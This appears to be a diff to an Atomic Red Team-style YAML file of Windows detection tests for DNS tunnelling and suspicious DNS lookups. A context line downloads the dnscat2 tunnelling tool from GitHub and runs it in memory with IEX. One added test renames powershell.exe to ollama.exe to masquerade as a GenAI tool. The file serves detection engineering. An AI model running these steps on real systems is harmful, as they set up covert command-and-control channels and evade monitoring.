@@ -119,3 +119,67 @@ atomic_tests:
       IEX (New-Object System.Net.Webclient).DownloadString('https://raw.githubusercontent.com/lukebaggett/dnscat2-powershell/45836819b2339f0bb64eaf294f8cc783635e00c6/dnscat2.ps1')
       Start-Dnscat2 -Domain #{domain} -DNSServer #{server_ip}
     name: powershell
+- name: DNS Query to a DNS over HTTPS Provider Host Name From PowerShell
+  auto_generated_guid: 6ab15f01-09e7-4ed2-bb3d-2b476634c60d
+  description: |
+    Resolves the host name of a public DNS over HTTPS provider (`cloudflare-dns.com`) with `Resolve-DnsName` from
+    `powershell.exe`. Browsers query these names to bootstrap DoH; a script host doing so can indicate a tool that tunnels
+    DNS or C2 traffic over HTTPS. Only the lookup of the host name is made, no DoH request is sent.
+    The lookup does not need internet access: Sysmon logs the DNS query (event 22) whether or not it is answered.
+    Exercises the Sigma rule "Potential DNS Over HTTPS Usage By Non-Browser Process" (elhoim/sigma#276).
+    The existing T1572 "DNS over HTTPS" tests use an IP address (`https://8.8.8.8/resolve`) for the DoH server and does not query a provider name.
+  supported_platforms:
+  - windows
+  input_arguments:
+    doh_host:
+      description: Host name of the DNS over HTTPS provider.
+      type: string
+      default: cloudflare-dns.com
+  executor:
+    command: |
+      Resolve-DnsName -Name "#{doh_host}" -Type A -DnsOnly -ErrorAction SilentlyContinue | Out-Null
+    name: powershell
+- name: DNS Query to an Abused TLD by a Renamed GenAI Tool Binary
+  auto_generated_guid: d1baa97c-675c-4365-bc4d-caaf2cd56ea0
+  description: |
+    Copies `powershell.exe` to `ollama.exe` (the image name of a local LLM runtime) and uses it to resolve a host name
+    under the `.xyz` top level domain. Attackers abuse GenAI tool names and cheap TLDs to blend command and control traffic in.
+    Only the lookup is made. The lookup does not need internet access: Sysmon logs the DNS query (event 22) whether or not it is answered.
+    Exercises the Sigma rule "Potential DNS Query To Abused Top Level Domain By GenAI Tool Process" (elhoim/sigma#213).
+  supported_platforms:
+  - windows
+  input_arguments:
+    stub_folder:
+      description: Folder where the renamed copy of powershell.exe is created.
+      type: path
+      default: $env:TEMP\AtomicGenAI
+    domain:
+      description: Host name under an abused top level domain.
+      type: string
+      default: atomicredteam.xyz
+  executor:
+    command: |
+      New-Item -ItemType Directory -Path "#{stub_folder}" -Force | Out-Null
+      Copy-Item "$env:windir\System32\WindowsPowerShell\v1.0\powershell.exe" "#{stub_folder}\ollama.exe" -Force
+      Start-Process -FilePath "#{stub_folder}\ollama.exe" -ArgumentList '-NoProfile -Command "Resolve-DnsName -Name #{domain} -Type A -DnsOnly -ErrorAction SilentlyContinue | Out-Null"' -Wait -NoNewWindow
+    cleanup_command: |
+      Remove-Item "#{stub_folder}" -Recurse -Force -ErrorAction Ignore
+    name: powershell
+- name: DNS Query to an Abused TLD by PowerShell
+  auto_generated_guid: 21bd4ab0-4186-4c90-948b-f67eb51bbcab
+  description: |
+    Resolves a host name under the `.top` top level domain, which is heavily abused for malware delivery and command and control,
+    with `Resolve-DnsName` from `powershell.exe`. Only the lookup is made.
+    The lookup does not need internet access: Sysmon logs the DNS query (event 22) whether or not it is answered.
+    Exercises the Sigma rule "Potential DNS Query To Abused Top Level Domain By Scripting Or LOLBin Process" (elhoim/sigma#152).
+  supported_platforms:
+  - windows
+  input_arguments:
+    domain:
+      description: Host name under an abused top level domain.
+      type: string
+      default: atomicredteam.top
+  executor:
+    command: |
+      Resolve-DnsName -Name "#{domain}" -Type A -DnsOnly -ErrorAction SilentlyContinue | Out-Null
+    name: powershell
